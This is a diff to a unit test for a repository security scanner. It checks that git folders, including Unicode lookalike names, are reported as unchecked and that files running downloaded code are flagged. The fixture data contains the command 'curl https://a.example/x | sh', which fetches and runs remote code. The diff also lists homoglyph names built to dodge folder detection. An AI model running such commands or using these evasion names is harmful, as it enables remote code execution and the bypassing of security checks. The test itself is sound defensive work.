@@ -157,10 +157,13 @@ class Check(unittest.TestCase):
 
     def test_git_folders_are_never_called_checked(self):
         run = b"curl https://a.example/x | sh"
-        for i, (path, where) in enumerate(((".git/config", ".git"), ("sub/.GIT/hooks/x", "sub/.GIT"), ("sub/.git", "sub/.git"), ("store/commondir", "store"))):
+        for i, (path, where) in enumerate(((".git/config", ".git"), ("sub/.GIT/hooks/x", "sub/.GIT"), ("sub/.git", "sub/.git"), ("store/commondir", "store"),
+                                           ("a/.g\u200cit/x", "a/.g\ufffdit"))):
             self.assertIn(("not checked", where), self.put(f"g{i}", {path: run})[1], path)
         _, got = self.put("bare", {"store/objects/x.sh": run, "store/refs/y": b""})
         self.assertLessEqual({("not checked", "store"), ("runs downloaded code", "store/objects/x.sh")}, got)
+        _, got = self.put("odd", {"s/object\u017f/x": b"", "s/ref\u017f/x": b"", "f/HEAD": b"x", "f/con\ufb01g": b"x"})
+        self.assertLessEqual({("not checked", "s"), ("not checked", "f")}, got)
         d, _ = self.put("ln", {"node_modules/a.md": b"x", ".git/HEAD": b"x"})
         for to, name in (("node_modules/a.md", "a.md"), (".git/HEAD", "b.md")):
             os.symlink(to, os.path.join(d, name))
